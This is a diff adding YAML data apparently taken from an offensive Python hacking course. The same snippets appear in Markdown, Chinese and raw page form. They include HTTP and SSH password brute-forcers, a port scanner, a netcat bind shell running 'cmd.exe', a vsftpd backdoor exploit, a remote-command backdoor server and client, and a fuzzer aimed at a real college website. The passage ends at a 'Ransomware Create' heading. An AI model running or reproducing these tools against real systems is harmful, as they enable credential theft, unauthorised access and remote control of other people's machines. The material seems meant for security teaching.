+    canvas1.create_window(150, 150, window=button1)\n\nroot.mainloop()\n```"
+  - '[PAGE 21]
+
+
+    # Scapy Example
+
+
+    ```
+
+    >>> sniff(count=4)
+
+    <Sniffed: TCP:4 UDP:0 ICMP:0 Other:0>
+
+    >>> a = _
+
+    >>> a.summary()
+
+    Ether / IP / TCP 10.0.0.115:50778 > 69.16.175.42:https A / Raw
+
+    Ether / IP / TCP 10.0.0.115:55572 > 72.25.64.32:https A / Raw
+
+    Ether / IP / TCP 69.16.175.42:https > 10.0.0.115:50778 A
+
+    Ether / IP / TCP 10.0.0.115:50155 > 52.6.25.218:https A / Raw
+
+    >>>
+
+    ```
+
+
+    ```
+
+    >>> sniff(count=4, prn=lambda x: x.summary())
+
+    Ether / IP / TCP 23.23.190.22:https > 10.0.0.115:50826 SA
+
+    Ether / IP / TCP 23.23.190.22:https > 10.0.0.115:50824 PA / Raw
+
+    Ether / IP / TCP 23.23.190.22:https > 10.0.0.115:50825 PA / Raw
+
+    Ether / IP / TCP 10.0.0.115:50826 > 23.23.190.22:https A
+
+    <Sniffed: TCP:4 UDP:0 ICMP:0 Other:0>
+
+    >>>
+
+    ```
+
+
+    ```
+
+    >>> sniff(iface="eth0", prn=lambda x: x.summary())
+
+    ```'
+- md: "## Part 3\n\n## Brute Force HTTP\n\n```python\nimport requests\nurl = input(\"\
+    Enter Target Url: \")\nusername = input(\"Enter Target Username: \")\nerror =\
+    \ input(\"Enter Wrong Password Error Message: \")\ntry:\n    def bruteCracking(username,url,error):\n\
+    \        for password in passwords:\n            password = password.strip()\n\
+    \            print(\"Trying:\" + password)\n            data_dict = {\"uname\"\
+    : username,\"pass\": password, \"login\":'submit'}\n            response = requests.post(url,\
+    \ data=data_dict)\n            if error in str(response.content):\n          \
+    \      pass\n            elif \"csrf\" in str(response.content):\n           \
+    \     print(\"CSRF Token Detected!! BruteF0rce Not Working This Website.\")\n\
+    \                exit()\n            else:\n                print(\"Username:\
+    \ ---> \" + username)\n                print(\"Password: ---> \" + password)\n\
+    \                exit()\nexcept:\n    print(\"Some Error Occurred Please Check\
+    \ Your Internet Connection !!\")\nwith open(\"wordlist.txt\", \"r\") as passwords:\n\
+    \    bruteCracking(username,url,error)\nprint(\"[!!] password not found in password\
+    \ list\")\n```\n\n## Brute Force SSH\n\n```python\n# Paramiko é uma Lib para implementação\
+    \ e gerenciamento de acesso SSH\nimport paramiko\nhost = \"10.0.0.139\"\nusuario\
+    \ = \"mrrobot\"\nsenhas = [\"root\", \"toor\", \"msfadmin\", \"test123\"]\n#senhas\
+    \ = \"wordlist.txt\"\n#Cria um objeto para se conectar ao servidor SSH\nconexao\
+    \ = paramiko.SSHClient()\n#Cria e adiciona chaves para a conexão SSH\nconexao.set_missing_host_key_policy(paramiko.AutoAddPolicy())\n\
+    \n# Aqui eu crio uma variavel wordlist que vai abrir o arquivo wordlist.txt\n\
+    #wordlist = open(senhas, \"r\")\n#for senha in wordlist:\n\n# Um loop para ele\
+    \ testar as senhas dentro do dicionario\nfor senha in senhas:\n    try:\n    \
+    \    #conecta-se ao servidor SSH. Caso não seja possivel conectar por usuario\
+    \ e senha invalido ele gera uma exceção\n        conexao.connect(host, username=usuario,\
+    \ password=senha, timeout=1)\n    #qualquer erro é de bom agrado!\n    except:\n\
+    \        pass\n    else:\n        print(\"User:\", usuario)\n        print(\"\
+    Pass:\", senha)\n        break\n    finally:\n        conexao.close()\n```\n\n\
+    ## Portscanner\n\n```python\nimport socket\n\nalvo = input(\"Digite o IP: \")\n\
+    \nfor porta in range(1, 65535):\n\n    cliente = socket.socket()\n    cliente.settimeout(0.05)\n\
+    \n    if cliente.connect_ex((alvo,porta)) == 0:\n        print(\"A porta esta\
+    \ aberta --->\", porta)\n```\n\n## Using regex to read logfile\n\n```python\n\
+    import re\n\nlogfile=\"sample-log.log\"\n\n#logreg=\"\\d{1,3}.\\d{1,3}.\\d{1,3}.\\\
+    d{1,3}.\\d{1,3}.\\d{1,3}\"\nlogreg2=\"https?://(?:[-\\w.]|(?:%[\\da-fA-Z]{2}))+\"\
+    \n\nwith open(logfile) as f:\n    fread = f.read()\n    ipinfo = re.findall(logreg2,\
+    \ fread)\n    print(ipinfo)\n```\n\n## Scapy ping\n\n```python\nfrom scapy.all\
+    \ import *\n\nendereco = input(\"Digite o IP: \")\n\nip = IP()\nping = ICMP()\n\
+    ip.destino = endereco\nreply = sr1(ip/ping)\nif reply.ttl < 65:\n    os = \"Linux\"\
+    \nelse:\n    os = \"Windows\"\nprint(\"O sistema alvo é: \" + os)\n```\n\n## Create\
+    \ Socket\n\n```python\nimport socket\nimport os\n\nHOST = \"10.0.0.115\"\nPORT\
+    \ = 4231\n\nwith socket.socket(socket.AF_INET, socket.SOCK_STREAM) as s:\n   \
+    \ s.bind((HOST, PORT))\n    s.listen()\n\n    con, end = s.accept()\n\n    with\
+    \ con:\n        print(f\"Conectado um dispositivo {end}\")\n        os.system(\"\
+    nc -nvlp 4444 -e cmd.exe\")\n        while True:\n            data = con.recv(1024)\n\
+    \            if not data:\n                break\n            con.sendall(data)\n\
+    ```\n\n## VSFTPD Exploit\n\n```python\nimport socket,os\n\ns = socket.socket(socket.AF_INET,\
+    \ socket.SOCK_STREAM)\ns.connect((\"10.0.0.139\", 21))\nr = s.recv(1024)\ns.send(b\"\
+    USER test:)\\r\\n\")\ns.send(b\"PASS 1234\\r\\n\")\nprint(\"Explorando...\")\n\
+    os.system(\"nc -nv 10.0.0.139 6200\")\n```\n\n## Part 4\n\n## Backdoor Server/Client\n\
+    \n```python\nimport socket\n\nHOST = '10.0.0.130'\nPORT = 4231\n\nserver = socket.socket()\n\
+    \nserver.bind((HOST, PORT))\nprint(\"Servidor iniciado\")\nprint(\"Aguardando\
+    \ cliente se conectar\")\n\nserver.listen(1)\n\nclient, client_end = server.accept()\n\
+    print(f\"{client_end} cliente conectado no servidor\")\n\nwhile True:\n    command\
+    \ = input('Insira os comandos: ')\n    command = command.encode()\n    client.send(command)\n\
+    \    print('Comando enviado')\n    saida = client.recv(1024)\n    saida = saida.decode(encoding='iso8859-1')\n\
+    \    print(f\"Saida: {saida}\")\n```\n\n```python\nimport socket\nimport subprocess\n\
+    \nREMOTE_HOST = '10.0.0.130'\nREMOTE_PORT = 4231\n\nclient = socket.socket()\n\
+    print(\"Iniciando conexao....\")\n\nclient.connect((REMOTE_HOST, REMOTE_PORT))\n\
+    print(\"Conexao iniciada\")\n\nwhile True:\n    print(\"Aguardando os comandos\"\
+    )\n    comando = client.recv(1024)\n    comando = comando.decode()\n\n    op =\
+    \ subprocess.Popen(comando, shell=True, stderr=subprocess.PIPE, stdout=subprocess.PIPE)\n\
+    \n    saida = op.stdout.read()\n    erro_saida = op.stderr.read()\n    print(\"\
+    Enviando a resposta\")\n    client.send(saida + erro_saida)\n```\n\n## Burp Suite\
+    \ Plugin #1\n\n```python\n# -*- coding: utf-8 -*-\nfrom burp import IBurpExtender\n\
+    from java.io import PrintWriter\nfrom java.lang import RuntimeException\n\nclass\
+    \ BurpExtender(IBurpExtender):\n\n    def registerExtenderCallbacks(self, callbacks):\n\
+    \n        callbacks.setExtensionName(\"Hello World\")\n\n        stdout = PrintWriter(callbacks.getStdout(),\
+    \ True)\n        stderr = PrintWriter(callbacks.getStderr(), True)\n\n       \
+    \ stdout.println(\"Aconteceu uma saida\")\n\n        stderr.println(\"Aconteceu\
+    \ um erro\")\n\n        callbacks.issueAlert(\"Alertas acontecendo\")\n\n    \
+    \    raise RuntimeException(\"Aconteceu uma excessão\")\n```\n\n## Burp Suite\
+    \ Plugin #2\n\n```python\n# -*- coding: utf-8 -*-\nfrom burp import IBurpExtender\n\
+    from java.io import PrintWriter\nfrom java.lang import RuntimeException\n\nclass\
+    \ BurpExtender(IBurpExtender):\n\n    def registerExtenderCallbacks(self, callbacks):\n\
+    \n        callbacks.setExtensionName(\"Hello World 2\")\n\n        for x in xrange(1,100):\n\
+    \            string = \"hello \" + str(x)\n            callbacks.printOutput(string)\n\
+    \        return\n```\n\n## Burp Suite Plugin #3\n\n```python\n# -*- coding: utf-8\
+    \ -*-\n\nfrom burp import IBurpExtender\n\nfrom burp import IHttpListener\nfrom\
+    \ java.io import PrintWriter\n\nHOST_FROM = \"10.0.0.139\"\n\nHOST_TO = \"www.pudim.com.br\"\
+    \n\nclass BurpExtender(IBurpExtender, IHttpListener):\n\n    def registerExtenderCallbacks(self,\
+    \ callbacks):\n        self._helpers = callbacks.getHelpers()\n\n        callbacks.setExtensionName(\"\
+    Redirect\")\n\n        self.stdout = PrintWriter(callbacks.getStdout(), True)\n\
+    \        self.stdout.println(\"Debug esta habilitado\")\n\n        callbacks.registerHttpListener(self)\n\
+    \n    def processHttpMessage(self, toolFlag, messageIsRequest, messageInfo):\n\
+    \n        self.stdout.println(\"Debug: Ele esta entrando na funcao processHttpMessage\"\
+    )\n\n        if not messageIsRequest:\n            self.stdout.println(\"Debug:\
+    \ Isso não é uma requisicao valida\")\n            return\n\n        if not messageIsRequest:\n\
+    \            self.stdout.println(\"Debug: Isso não é uma requisicao valida\")\n\
+    \            return\n\n        httpService = messageInfo.getHttpService()\n  \
+    \      self.stdout.print(\"Debug: Entrando no httpservice\")\n        self.stdout.println(httpService)\n\
+    \        self.stdout.print(\"Debug: Entrando no httpservice.gethost()\")\n   \
+    \     self.stdout.println(httpService.getHost())\n        self.stdout.print(\"\
+    Debug: Entrando na HOST_TO\")\n        self.stdout.println(HOST_TO)\n        self.stdout.print(\"\
+    Debug: Entrando no HOST_FROM\")\n        self.stdout.println(HOST_FROM)\n\n  \
+    \      if(HOST_FROM == httpService.getHost()):\n            self.stdout.println(\"\
+    Debug: HOST_TO e HOST_FROM são os mesmos IPs\")\n            messageInfo.setHttpService(self._helpers.buildHttpService(HOST_TO,\
+    \ httpService.getPort(), httpService.getProtocol()))\n            self.stdout.println(\"\
+    Debug: Se o HOST_FROM for diferente mude para o HOST_TO\")\n            self.stdout.println(httpService)\n\
+    ```\n\n## Web Fuzzing\n\n```python\nimport requests\n\nimport io\n\nfrom fake_useragent\
+    \ import UserAgent\n\nua = UserAgent()\n\nuser_agent = ua.random\n\nhost=\"https://www.faculdadevincit.edu.br/\"\
+    \n\nword = 'wordlist.txt'\n\nwith open(word) as wl:\n    line = wl.readline()\n\
+    \n    while line:\n        combinar = host+line.strip()\n        r = requests.get(combinar,\
+    \ headers={'User-Agent': user_agent})\n        if r.status_code == 200:\n    \
+    \        print(combinar)\n        line = wl.readline()\n```"
+  mdcn: "## 第三部分\n\n## 暴力破解 HTTP\n\n```python\nimport requests\nurl = input(\"Enter\
+    \ Target Url: \")\nusername = input(\"Enter Target Username: \")\nerror = input(\"\
+    Enter Wrong Password Error Message: \")\ntry:\n    def bruteCracking(username,url,error):\n\
+    \        for password in passwords:\n            password = password.strip()\n\
+    \            print(\"Trying:\" + password)\n            data_dict = {\"uname\"\
+    : username,\"pass\": password, \"login\":'submit'}\n            response = requests.post(url,\
+    \ data=data_dict)\n            if error in str(response.content):\n          \
+    \      pass\n            elif \"csrf\" in str(response.content):\n           \
+    \     print(\"CSRF Token Detected!! BruteF0rce Not Working This Website.\")\n\
+    \                exit()\n            else:\n                print(\"Username:\
+    \ ---> \" + username)\n                print(\"Password: ---> \" + password)\n\
+    \                exit()\nexcept:\n    print(\"Some Error Occurred Please Check\
+    \ Your Internet Connection !!\")\nwith open(\"wordlist.txt\", \"r\") as passwords:\n\
+    \    bruteCracking(username,url,error)\nprint(\"[!!] password not found in password\
+    \ list\")\n```\n\n## 暴力破解 SSH\n\n```python\n# Paramiko é uma Lib para implementação\
+    \ e gerenciamento de acesso SSH\nimport paramiko\nhost = \"10.0.0.139\"\nusuario\
+    \ = \"mrrobot\"\nsenhas = [\"root\", \"toor\", \"msfadmin\", \"test123\"]\n#senhas\
+    \ = \"wordlist.txt\"\n#Cria um objeto para se conectar ao servidor SSH\nconexao\
+    \ = paramiko.SSHClient()\n#Cria e adiciona chaves para a conexão SSH\nconexao.set_missing_host_key_policy(paramiko.AutoAddPolicy())\n\
+    \n# Aqui eu crio uma variavel wordlist que vai abrir o arquivo wordlist.txt\n\
+    #wordlist = open(senhas, \"r\")\n#for senha in wordlist:\n\n# Um loop para ele\
+    \ testar as senhas dentro do dicionario\nfor senha in senhas:\n    try:\n    \
+    \    #conecta-se ao servidor SSH. Caso não seja possivel conectar por usuario\
+    \ e senha invalido ele gera uma exceção\n        conexao.connect(host, username=usuario,\
+    \ password=senha, timeout=1)\n    #qualquer erro é de bom agrado!\n    except:\n\
+    \        pass\n    else:\n        print(\"User:\", usuario)\n        print(\"\
+    Pass:\", senha)\n        break\n    finally:\n        conexao.close()\n```\n\n\
+    ## 端口扫描器\n\n```python\nimport socket\n\nalvo = input(\"Digite o IP: \")\n\nfor\
+    \ porta in range(1, 65535):\n\n    cliente = socket.socket()\n    cliente.settimeout(0.05)\n\
+    \n    if cliente.connect_ex((alvo,porta)) == 0:\n        print(\"A porta esta\
+    \ aberta --->\", porta)\n```\n\n## 使用正则表达式读取日志文件\n\n```python\nimport re\n\nlogfile=\"\
+    sample-log.log\"\n\n#logreg=\"\\d{1,3}.\\d{1,3}.\\d{1,3}.\\d{1,3}.\\d{1,3}.\\\
+    d{1,3}\"\nlogreg2=\"https?://(?:[-\\w.]|(?:%[\\da-fA-Z]{2}))+\"\n\nwith open(logfile)\
+    \ as f:\n    fread = f.read()\n    ipinfo = re.findall(logreg2, fread)\n    print(ipinfo)\n\
+    ```\n\n## Scapy ping\n\n```python\nfrom scapy.all import *\n\nendereco = input(\"\
+    Digite o IP: \")\n\nip = IP()\nping = ICMP()\nip.destino = endereco\nreply = sr1(ip/ping)\n\
+    if reply.ttl < 65:\n    os = \"Linux\"\nelse:\n    os = \"Windows\"\nprint(\"\
+    O sistema alvo é: \" + os)\n```\n\n## 创建套接字\n\n```python\nimport socket\nimport\
+    \ os\n\nHOST = \"10.0.0.115\"\nPORT = 4231\n\nwith socket.socket(socket.AF_INET,\
+    \ socket.SOCK_STREAM) as s:\n    s.bind((HOST, PORT))\n    s.listen()\n\n    con,\
+    \ end = s.accept()\n\n    with con:\n        print(f\"Conectado um dispositivo\
+    \ {end}\")\n        os.system(\"nc -nvlp 4444 -e cmd.exe\")\n        while True:\n\
+    \            data = con.recv(1024)\n            if not data:\n               \
+    \ break\n            con.sendall(data)\n```\n\n## VSFTPD 漏洞利用\n\n```python\nimport\
+    \ socket,os\n\ns = socket.socket(socket.AF_INET, socket.SOCK_STREAM)\ns.connect((\"\
+    10.0.0.139\", 21))\nr = s.recv(1024)\ns.send(b\"USER test:)\\r\\n\")\ns.send(b\"\
+    PASS 1234\\r\\n\")\nprint(\"Explorando...\")\nos.system(\"nc -nv 10.0.0.139 6200\"\
+    )\n```\n\n## 第四部分\n\n## 后门服务器/客户端\n\n```python\nimport socket\n\nHOST = '10.0.0.130'\n\
+    PORT = 4231\n\nserver = socket.socket()\n\nserver.bind((HOST, PORT))\nprint(\"\
+    Servidor iniciado\")\nprint(\"Aguardando cliente se conectar\")\n\nserver.listen(1)\n\
+    \nclient, client_end = server.accept()\nprint(f\"{client_end} cliente conectado\
+    \ no servidor\")\n\nwhile True:\n    command = input('Insira os comandos: ')\n\
+    \    command = command.encode()\n    client.send(command)\n    print('Comando\
+    \ enviado')\n    saida = client.recv(1024)\n    saida = saida.decode(encoding='iso8859-1')\n\
+    \    print(f\"Saida: {saida}\")\n```\n\n```python\nimport socket\nimport subprocess\n\
+    \nREMOTE_HOST = '10.0.0.130'\nREMOTE_PORT = 4231\n\nclient = socket.socket()\n\
+    print(\"Iniciando conexao....\")\n\nclient.connect((REMOTE_HOST, REMOTE_PORT))\n\
+    print(\"Conexao iniciada\")\n\nwhile True:\n    print(\"Aguardando os comandos\"\
+    )\n    comando = client.recv(1024)\n    comando = comando.decode()\n\n    op =\
+    \ subprocess.Popen(comando, shell=True, stderr=subprocess.PIPE, stdout=subprocess.PIPE)\n\
+    \n    saida = op.stdout.read()\n    erro_saida = op.stderr.read()\n    print(\"\
+    Enviando a resposta\")\n    client.send(saida + erro_saida)\n```\n\n## Burp Suite\
+    \ 插件 #1\n\n```python\n# -*- coding: utf-8 -*-\nfrom burp import IBurpExtender\n\
+    from java.io import PrintWriter\nfrom java.lang import RuntimeException\n\nclass\
+    \ BurpExtender(IBurpExtender):\n\n    def registerExtenderCallbacks(self, callbacks):\n\
+    \n        callbacks.setExtensionName(\"Hello World\")\n\n        stdout = PrintWriter(callbacks.getStdout(),\
+    \ True)\n        stderr = PrintWriter(callbacks.getStderr(), True)\n\n       \
+    \ stdout.println(\"Aconteceu uma saida\")\n\n        stderr.println(\"Aconteceu\
+    \ um erro\")\n\n        callbacks.issueAlert(\"Alertas acontecendo\")\n\n    \
+    \    raise RuntimeException(\"Aconteceu uma excessão\")\n```\n\n## Burp Suite\
+    \ 插件 #2\n\n```python\n# -*- coding: utf-8 -*-\nfrom burp import IBurpExtender\n\
+    from java.io import PrintWriter\nfrom java.lang import RuntimeException\n\nclass\
+    \ BurpExtender(IBurpExtender):\n\n    def registerExtenderCallbacks(self, callbacks):\n\
+    \n        callbacks.setExtensionName(\"Hello World 2\")\n\n        for x in xrange(1,100):\n\
+    \            string = \"hello \" + str(x)\n            callbacks.printOutput(string)\n\
+    \        return\n```\n\n## Burp Suite 插件 #3\n\n```python\n# -*- coding: utf-8\
+    \ -*-\n\nfrom burp import IBurpExtender\n\nfrom burp import IHttpListener\nfrom\
+    \ java.io import PrintWriter\n\nHOST_FROM = \"10.0.0.139\"\n\nHOST_TO = \"www.pudim.com.br\"\
+    \n\nclass BurpExtender(IBurpExtender, IHttpListener):\n\n    def registerExtenderCallbacks(self,\
+    \ callbacks):\n        self._helpers = callbacks.getHelpers()\n\n        callbacks.setExtensionName(\"\
+    Redirect\")\n\n        self.stdout = PrintWriter(callbacks.getStdout(), True)\n\
+    \        self.stdout.println(\"Debug esta habilitado\")\n\n        callbacks.registerHttpListener(self)\n\
+    \n    def processHttpMessage(self, toolFlag, messageIsRequest, messageInfo):\n\
+    \n        self.stdout.println(\"Debug: Ele esta entrando na funcao processHttpMessage\"\
+    )\n\n        if not messageIsRequest:\n            self.stdout.println(\"Debug:\
+    \ Isso não é uma requisicao valida\")\n            return\n\n        if not messageIsRequest:\n\
+    \            self.stdout.println(\"Debug: Isso não é uma requisicao valida\")\n\
+    \            return\n\n        httpService = messageInfo.getHttpService()\n  \
+    \      self.stdout.print(\"Debug: Entrando no httpservice\")\n        self.stdout.println(httpService)\n\
+    \        self.stdout.print(\"Debug: Entrando no httpservice.gethost()\")\n   \
+    \     self.stdout.println(httpService.getHost())\n        self.stdout.print(\"\
+    Debug: Entrando na HOST_TO\")\n        self.stdout.println(HOST_TO)\n        self.stdout.print(\"\
+    Debug: Entrando no HOST_FROM\")\n        self.stdout.println(HOST_FROM)\n\n  \
+    \      if(HOST_FROM == httpService.getHost()):\n            self.stdout.println(\"\
+    Debug: HOST_TO e HOST_FROM são os mesmos IPs\")\n            messageInfo.setHttpService(self._helpers.buildHttpService(HOST_TO,\
+    \ httpService.getPort(), httpService.getProtocol()))\n            self.stdout.println(\"\
+    Debug: Se o HOST_FROM for diferente mude para o HOST_TO\")\n            self.stdout.println(httpService)\n\
+    ```\n\n## Web 模糊测试\n\n```python\nimport requests\n\nimport io\n\nfrom fake_useragent\
+    \ import UserAgent\n\nua = UserAgent()\n\nuser_agent = ua.random\n\nhost=\"https://www.faculdadevincit.edu.br/\"\
+    \n\nword = 'wordlist.txt'\n\nwith open(word) as wl:\n    line = wl.readline()\n\
+    \n    while line:\n        combinar = host+line.strip()\n        r = requests.get(combinar,\
+    \ headers={'User-Agent': user_agent})\n        if r.status_code == 200:\n    \
+    \        print(combinar)\n        line = wl.readline()\n```"
+  merge: 0
+  raw:
+  - '[PAGE 22]
+
+
+    # Part 3'
+  - "[PAGE 23]\n\n# Brute Force HTTP\n\n```\nimport requests\nurl = input(\"Enter\
+    \ Target Url: \")\nusername = input(\"Enter Target Username: \")\nerror = input(\"\
+    Enter Wrong Password Error Message: \")\ntry:\n    def bruteCracking(username,url,error):\n\
+    \        for password in passwords:\n            password = password.strip()\n\
+    \            print(\"Trying:\" + password)\n            data_dict = {\"uname\"\
+    : username,\"pass\": password, \"login\":'submit'}\n            response = requests.post(url,\
+    \ data=data_dict)\n            if error in str(response.content):\n          \
+    \      pass\n            elif \"csrf\" in str(response.content):\n           \
+    \     print(\"CSRF Token Detected!! BruteF0rce Not Working This Website.\")\n\
+    \                exit()\n            else:\n                print(\"Username:\
+    \ ---> \" + username)\n                print(\"Password: ---> \" + password)\n\
+    \                exit()\nexcept:\n    print(\"Some Error Occurred Please Check\
+    \ Your Internet Connection !!\")\nwith open(\"wordlist.txt\", \"r\") as passwords:\n\
+    \    bruteCracking(username,url,error)\nprint(\"[!!] password not found in password\
+    \ list\")\n```"
+  - "[PAGE 24]\n\n# Brute Force SSH\n\n```\n# Paramiko é uma Lib para implementação\
+    \ e gerenciamento de acesso SSH\nimport paramiko\nhost = \"10.0.0.139\"\nusuario\
+    \ = \"mrrobot\"\nsenhas = [\"root\", \"toor\", \"msfadmin\", \"test123\"]\n#senhas\
+    \ = \"wordlist.txt\"\n#Cria um objeto para se conectar ao servidor SSH\nconexao\
+    \ = paramiko.SSHClient()\n#Cria e adiciona chaves para a conexão SSH\nconexao.set_missing_host_key_policy(paramiko.AutoAddPolicy())\n\
+    \n# Aqui eu crio uma variavel wordlist que vai abrir o arquivo wordlist.txt\n\
+    #wordlist = open(senhas, \"r\")\n#for senha in wordlist:\n\n# Um loop para ele\
+    \ testar as senhas dentro do dicionario\nfor senha in senhas:\n    try:\n    \
+    \    #conecta-se ao servidor SSH. Caso não seja possivel conectar por usuario\
+    \ e senha invalido ele gera uma exceção\n        conexao.connect(host, username=usuario,\
+    \ password=senha, timeout=1)\n    #qualquer erro é de bom agrado!\n    except:\n\
+    \        pass\n    else:\n        print(\"User:\", usuario)\n        print(\"\
+    Pass:\", senha)\n        break\n    finally:\n        conexao.close()\n```"
+  - "[PAGE 25]\n\n# Portscanner\n\n```\nimport socket\n\nalvo = input(\"Digite o IP:\
+    \ \")\n\nfor porta in range(1, 65535):\n\n    cliente = socket.socket()\n    cliente.settimeout(0.05)\n\
+    \n    if cliente.connect_ex((alvo,porta)) == 0:\n        print(\"A porta esta\
+    \ aberta --->\", porta)\n```"
+  - "[PAGE 26]\n\n# Using regex to read logfile\n\n```\nimport re\n\nlogfile=\"sample-log.log\"\
+    \n\n#logreg=\"\\d{1,3}.\\d{1,3}.\\d{1,3}.\\d{1,3}.\\d{1,3}.\\d{1,3}\"\nlogreg2=\"\
+    https?://(?:[-\\w.]|(?:%[\\da-fA-Z]{2}))+\"\n\nwith open(logfile) as f:\n    fread\
+    \ = f.read()\n    ipinfo = re.findall(logreg2, fread)\n    print(ipinfo)\n```"
+  - "[PAGE 27]\n\n# Scapy ping\n\n```\nfrom scapy.all import *\n\nendereco = input(\"\
+    Digite o IP: \")\n\nip = IP()\nping = ICMP()\nip.destino = endereco\nreply = sr1(ip/ping)\n\
+    if reply.ttl < 65:\n    os = \"Linux\"\nelse:\n    os = \"Windows\"\nprint(\"\
+    O sistema alvo é: \" + os)\n```"
+  - "[PAGE 28]\n\n# Create Socket\n\n```\nimport socket\nimport os\n\nHOST = \"10.0.0.115\"\
+    \nPORT = 4231\n\nwith socket.socket(socket.AF_INET, socket.SOCK_STREAM) as s:\n\
+    \    s.bind((HOST, PORT))\n    s.listen()\n\n    con, end = s.accept()\n\n   \
+    \ with con:\n        print(f\"Conectado um dispositivo {end}\")\n        os.system(\"\
+    nc -nvlp 4444 -e cmd.exe\")\n        while True:\n            data = con.recv(1024)\n\
+    \            if not data:\n                break\n            con.sendall(data)\n\
+    ```"
+  - '[PAGE 29]
+
+
+    # VSFTPD Exploit
+
+
+    ```
+
+    import socket,os
+
+
+    s = socket.socket(socket.AF_INET, socket.SOCK_STREAM)
+
+    s.connect(("10.0.0.139", 21))
+
+    r = s.recv(1024)
+
+    s.send(b"USER test:)\r\n")
+
+    s.send(b"PASS 1234\r\n")
+
+    print("Explorando...")
+
+    os.system("nc -nv 10.0.0.139 6200")
+
+    ```'
+  - '[PAGE 30]
+
+
+    # Part 4'
+  - "[PAGE 31]\n\n# Backdoor Server/Client\n\n```\nimport socket\n\nHOST = '10.0.0.130'\n\
+    PORT = 4231\n\nserver = socket.socket()\n\nserver.bind((HOST, PORT))\nprint(\"\
+    Servidor iniciado\")\nprint(\"Aguardando cliente se conectar\")\n\nserver.listen(1)\n\
+    \nclient, client_end = server.accept()\nprint(f\"{client_end} cliente conectado\
+    \ no servidor\")\n\nwhile True:\n    command = input('Insira os comandos: ')\n\
+    \    command = command.encode()\n    client.send(command)\n    print('Comando\
+    \ enviado')\n    saida = client.recv(1024)\n    saida = saida.decode(encoding='iso8859-1')\n\
+    \    print(f\"Saida: {saida}\")\n```\n\n```\nimport socket\nimport subprocess\n\
+    \nREMOTE_HOST = '10.0.0.130'\nREMOTE_PORT = 4231\n\nclient = socket.socket()\n\
+    print(\"Iniciando conexao....\")\n\nclient.connect((REMOTE_HOST, REMOTE_PORT))\n\
+    print(\"Conexao iniciada\")\n\nwhile True:\n    print(\"Aguardando os comandos\"\
+    )\n    comando = client.recv(1024)\n    comando = comando.decode()\n\n    op =\
+    \ subprocess.Popen(comando, shell=True, stderr=subprocess.PIPE, stdout=subprocess.PIPE)\n\
+    \n    saida = op.stdout.read()\n    erro_saida = op.stderr.read()\n    print(\"\
+    Enviando a resposta\")\n    client.send(saida + erro_saida)\n```"
+  - "[PAGE 32]\n\n# Burp Suite Plugin #1\n\n```\n# -*- coding: utf-8 -*-\nfrom burp\
+    \ import IBurpExtender\nfrom java.io import PrintWriter\nfrom java.lang import\
+    \ RuntimeException\n\nclass BurpExtender(IBurpExtender):\n\n    def registerExtenderCallbacks(self,\
+    \ callbacks):\n\n        callbacks.setExtensionName(\"Hello World\")\n\n     \
+    \   stdout = PrintWriter(callbacks.getStdout(), True)\n        stderr = PrintWriter(callbacks.getStderr(),\
+    \ True)\n\n        stdout.println(\"Aconteceu uma saida\")\n\n        stderr.println(\"\
+    Aconteceu um erro\")\n\n        callbacks.issueAlert(\"Alertas acontecendo\")\n\
+    \n        raise RuntimeException(\"Aconteceu uma excessão\")\n```"
+  - "[PAGE 33]\n\n# Burp Suite Plugin #2\n\n```\n# -*- coding: utf-8 -*-\nfrom burp\
+    \ import IBurpExtender\nfrom java.io import PrintWriter\nfrom java.lang import\
+    \ RuntimeException\n\nclass BurpExtender(IBurpExtender):\n\n    def registerExtenderCallbacks(self,\
+    \ callbacks):\n\n        callbacks.setExtensionName(\"Hello World 2\")\n\n   \
+    \     for x in xrange(1,100):\n            string = \"hello \" + str(x)\n    \
+    \        callbacks.printOutput(string)\n        return\n```"
+  - "[PAGE 34]\n\n# Burp Suite Plugin #3\n\n```\n# -*- coding: utf-8 -*-\n\nfrom burp\
+    \ import IBurpExtender\n\nfrom burp import IHttpListener\nfrom java.io import\
+    \ PrintWriter\n\nHOST_FROM = \"10.0.0.139\"\n\nHOST_TO = \"www.pudim.com.br\"\n\
+    \nclass BurpExtender(IBurpExtender, IHttpListener):\n\n    def registerExtenderCallbacks(self,\
+    \ callbacks):\n        self._helpers = callbacks.getHelpers()\n\n        callbacks.setExtensionName(\"\
+    Redirect\")\n\n        self.stdout = PrintWriter(callbacks.getStdout(), True)\n\
+    \        self.stdout.println(\"Debug esta habilitado\")\n\n        callbacks.registerHttpListener(self)\n\
+    \n    def processHttpMessage(self, toolFlag, messageIsRequest, messageInfo):\n\
+    \n        self.stdout.println(\"Debug: Ele esta entrando na funcao processHttpMessage\"\
+    )\n\n        if not messageIsRequest:\n            self.stdout.println(\"Debug:\
+    \ Isso não é uma requisicao valida\")\n            return\n\n        if not messageIsRequest:\n\
+    \            self.stdout.println(\"Debug: Isso não é uma requisicao valida\")\n\
+    \            return\n\n        httpService = messageInfo.getHttpService()\n  \
+    \      self.stdout.print(\"Debug: Entrando no httpservice\")\n        self.stdout.println(httpService)\n\
+    \        self.stdout.print(\"Debug: Entrando no httpservice.gethost()\")\n   \
+    \     self.stdout.println(httpService.getHost())\n        self.stdout.print(\"\
+    Debug: Entrando na HOST_TO\")\n        self.stdout.println(HOST_TO)\n        self.stdout.print(\"\
+    Debug: Entrando no HOST_FROM\")\n        self.stdout.println(HOST_FROM)\n\n  \
+    \      if(HOST_FROM == httpService.getHost()):\n            self.stdout.println(\"\
+    Debug: HOST_TO e HOST_FROM são os mesmos IPs\")\n            messageInfo.setHttpService(self._helpers.buildHttpService(HOST_TO,\
+    \ httpService.getPort(), httpService.getProtocol()))\n            self.stdout.println(\"\
+    Debug: Se o HOST_FROM for diferente mude para o HOST_TO\")\n            self.stdout.println(httpService)\n\
+    ```"
+  - "[PAGE 35]\n\n# Web Fuzzing\n\n```\nimport requests\n\nimport io\n\nfrom fake_useragent\
+    \ import UserAgent\n\nua = UserAgent()\n\nuser_agent = ua.random\n\nhost=\"https://www.faculdadevincit.edu.br/\"\
+    \n\nword = 'wordlist.txt'\n\nwith open(word) as wl:\n    line = wl.readline()\n\
+    \n    while line:\n        combinar = host+line.strip()\n        r = requests.get(combinar,\
+    \ headers={'User-Agent': user_agent})\n        if r.status_code == 200:\n    \
+    \        print(combinar)\n        line = wl.readline()\n```"
+- md: "## Cloning website\n\n```python\nfrom pywebcopy import save_webpage\n\nkwargs\
+    \ = {'project_name': 'uniciv site'}\n\nsave_webpage(\n    url='https://tcm-sec.com/',\n\
+    \    project_folder='pycopy/',\n    **kwargs\n)\n```\n\n## Ransomware Create\n\
